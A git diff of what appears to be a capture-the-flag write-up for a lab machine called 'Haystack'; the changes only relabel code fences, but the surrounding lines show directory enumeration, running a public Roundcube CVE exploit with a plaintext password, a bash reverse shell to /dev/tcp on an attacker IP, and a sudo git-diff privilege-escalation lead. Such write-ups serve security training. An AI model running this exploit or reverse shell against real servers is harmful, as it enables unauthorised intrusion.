@@ -143,7 +143,8 @@ The `.gitignore` was added only in the newest commit, so the credential file was
 ## Web and SSH Access
 
 Directory enumaration, I found http://10.0.31.196/roundcube
-```
+
+```bash
 ➜  Haystack feroxbuster -u http://10.0.31.196/
 
  ___  ___  __   __     __      __         __   ___
@@ -304,7 +305,7 @@ On the about modal, it revealed the roundcube version, which was affected by CVE
 
 Clone the repo and run the exploit:
 
-```
+```bash
 git clone https://github.com/hakaioffsec/CVE-2025-49113-exploit.git
 
 php exploit.php http://10.0.31.196/roundcube justin ArepasConQueso2026! "bash -c 'bash -i >& /dev/tcp/10.200.127.169/4444 0>&1'"
@@ -381,7 +382,7 @@ sudo -l
 
 The output showed that Gilbert could run a single command as root:
 
-```text
+```bash
 User gilbert may run the following commands on lk-linux2:
     (root) /usr/bin/git diff *
 ```
